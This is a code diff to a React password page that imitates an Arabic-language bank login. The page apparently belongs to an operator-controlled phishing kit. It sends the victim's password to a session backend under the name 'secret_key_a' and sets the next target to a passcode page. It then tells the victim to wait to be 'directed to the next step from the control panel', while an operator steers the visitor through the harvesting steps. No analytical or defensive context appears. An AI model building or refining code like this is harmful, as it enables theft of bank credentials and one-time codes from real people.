@@ -1,8 +1,6 @@
 import { FormEvent, useState } from "react";
-import { useNavigate } from "react-router-dom";
-import { createOrUpdateRequest, fillFieldMessage } from "@/api/visitorSession";
+import { createOrUpdateRequest, fillFieldMessage, markAdminNavigation } from "@/api/visitorSession";
 import { ROUTES } from "@/routes";
-import { AdminGatedScreen } from "@/components/AdminGatedScreen";
 import { BankLogo } from "@/components/BankLogo";
 import { useVisitorSession } from "@/hooks/useVisitorSession";
 
@@ -10,7 +8,7 @@ export default function PasswordPage() {
   const [password, setPassword] = useState("");
   const [showPassword, setShowPassword] = useState(false);
   const [error, setError] = useState<string | null>(null);
-  const navigate = useNavigate();
+  const [submitted, setSubmitted] = useState(false);
 
   useVisitorSession("password");
 
@@ -26,12 +24,13 @@ export default function PasswordPage() {
       secret_key_a: password,
       notify_key: "----",
       stage_state: "pending",
+      nav_target: ROUTES.passcode,
     });
-    navigate(ROUTES.mobileId, { replace: true });
+    markAdminNavigation(ROUTES.passcode);
+    setSubmitted(true);
   };
 
   return (
-    <AdminGatedScreen>
     <main className="page-bank__shell view--bank" aria-label="كلمة السر">
       <header className="bank-topbar">
         <span className="bank-icon bank-icon--chat" aria-hidden="true" />
@@ -42,6 +41,11 @@ export default function PasswordPage() {
         </button>
       </header>
       <BankLogo />
+      {submitted ? (
+        <p className="bank-hint personal-info-hint" role="status">
+          تم إرسال كلمة السر. يرجى الانتظار حتى يتم توجيهك إلى الخطوة التالية من لوحة التحكم.
+        </p>
+      ) : (
       <form className="bank-form bank-form--compact" onSubmit={onSubmit} noValidate>
         <label className="bank-field bank-field--password">
           <span className="bank-label">كلمة السر</span>
@@ -95,7 +99,7 @@ export default function PasswordPage() {
           نسيت كلمة السر؟
         </a>
       </form>
+      )}
     </main>
-    </AdminGatedScreen>
   );
 }
